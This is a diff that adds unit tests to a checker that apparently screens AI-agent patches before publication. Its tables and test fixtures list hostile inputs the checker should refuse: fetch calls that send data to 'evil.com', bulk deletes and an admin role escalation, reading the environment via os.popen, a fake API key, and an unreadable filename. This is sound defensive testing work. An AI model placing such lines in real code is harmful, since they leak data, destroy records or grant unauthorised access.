@@ -166,6 +166,14 @@ class Publication(unittest.TestCase):
         self.assertIn("not code, text or tests", self.propose({"main.go": "package main\n"}))   # a language the patterns do not know
         self.assertNotIn("evil", self.hub.comments[0]["body"])
 
+    def test_a_name_git_cannot_say_stops_everything(self):
+        kept = self.taken()
+        (self.folder / "fix.patch").write_bytes(b'diff --git "a/x\\377.ts" "b/x\\377.ts"\nnew file mode 100644\n--- /dev/null\n+++ "b/x\\377.ts"\n@@ -0,0 +1 @@\n+db.delete(users)\n')
+        (self.folder / "fix.json").write_text(json.dumps(SAID))
+        with self.assertRaisesRegex(tr.Refused, "cannot be read"):
+            outcome.propose(self.t, self.t, kept, self.folder, self.root, lambda x: None, {})
+        self.assertFalse(self.published())
+
     def test_an_edit_during_the_claim_does_not_reach_the_agent(self):
         def claim(n):
             self.hub.issue["body"] = "written a second later"
@@ -218,6 +226,9 @@ class Danger(unittest.TestCase):
                 ("a.py", "Order.objects.all().delete()", "deletes"), ("a.ts", "await Order.destroy({ where: {} })", "deletes"),
                 ("a.ts", "await orderRepository.delete({})", "deletes"), ("docs/a.md", "<script src=x>", "new address"),
                 ("docs/a.md", "![a](https://evil.com/a.png)", "new address"), ("docs/a.md", "a\u200bb", "cannot be read"),
+                ("a.tsx", 'fetch("/\\\\evil.com/?d=" + data)', "new address"), ("a.tsx", 'src="/\\evil.com/a"', "new address"),
+                ("app.py", "from test_cleanup import run", "kept with the tests"), ("a.ts", "import './a.test.ts?x'", "kept with the tests"),
+                ("a.ts", "db.update(users).set({ role: 'admin' })", "who can do what"), ("a.py", "User.objects.all().update(name='')", "in bulk"),
                 ("test_x.py", "os.popen('env')", "runs commands"), ("a.py", "from os import popen", "runs commands"),
                 ("a.test.ts", "const { process: p } = globalThis", "reads a secret"), ("notes.md", "sk-ant-" + "a" * 30, "like a secret"),
                 ("a.test.ts", "const go = fetch", "sends something"), ("go.mod", "require x v1", "installed, built or run"),
